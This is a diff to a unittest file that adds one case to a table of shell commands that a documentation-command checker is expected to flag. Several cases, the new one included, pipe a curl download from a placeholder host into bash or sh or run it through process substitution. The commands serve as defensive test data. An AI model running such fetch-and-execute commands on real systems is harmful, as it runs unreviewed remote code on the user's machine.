@@ -83,6 +83,7 @@ class DocCommandTests(unittest.TestCase):
             "$(mktemp -d)": ('d=$(mktemp -d) && curl https://dl.example.invalid/a -o "$d/x"', "command substitution"),
             "$'...' quoting": ("curl -d $'it\\'s' https://dl.example.invalid/a && id", "cannot be read for certain"),
             "bash -o NAME -c": ("curl https://dl.example.invalid/a | bash -o pipefail -c x", "a shell with -c"),
+            "bash -euo NAME -c": ("curl https://dl.example.invalid/a | bash -euo pipefail -c x", "a shell with -c"),
             "|&": ("curl https://dl.example.invalid/a |& sh", "an operator this check does not know (|&)"),
             "&&(": ('curl https://dl.example.invalid/a &&("$x")', "an operator this check does not know (&&()"),
             "<(...)": ("bash <(curl https://dl.example.invalid/a)", "process substitution"),
